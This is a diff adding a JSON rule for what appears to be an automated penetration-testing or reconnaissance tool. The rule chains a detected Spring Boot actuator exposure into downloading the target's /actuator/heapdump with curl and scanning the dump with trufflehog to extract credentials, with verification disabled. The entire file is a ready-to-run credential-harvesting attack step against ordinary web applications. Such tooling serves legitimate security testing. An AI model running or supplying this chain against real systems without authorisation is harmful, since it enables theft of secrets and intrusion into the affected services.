@@ -1,0 +1,55 @@
+{
+  "id": "R-CHAIN-ACTUATOR-HEAPDUMP",
+  "name": "Actuator → heap dump → credentials",
+  "category": "chain",
+  "when": {
+    "all": [
+      {
+        "fact": "class",
+        "op": "contains",
+        "value": "exposure.actuator_env"
+      }
+    ]
+  },
+  "then": {
+    "hypothesis": "Extract credentials from a heap dump",
+    "actions": [
+      {
+        "instrument": "recon-curl",
+        "kind": "probe",
+        "params": {
+          "timeout": 120,
+          "headers": "User-Agent: {ua}",
+          "fail": true,
+          "max_filesize": "2G",
+          "out": "{out}/heapdump.hprof"
+        },
+        "target": "{url}/actuator/heapdump",
+        "timeout": 180,
+        "requires": [
+          "out",
+          "ua"
+        ]
+      },
+      {
+        "instrument": "recon-trufflehog",
+        "kind": "scan",
+        "params": {
+          "path": "{out}/heapdump.hprof",
+          "json": true,
+          "no_verification": true
+        },
+        "target": "{host}",
+        "timeout": 300,
+        "requires": [
+          "out"
+        ]
+      }
+    ],
+    "on_hit_class": "secret.leak",
+    "priority": {
+      "impact": 0.85,
+      "cost": 0.25
+    }
+  }
+}
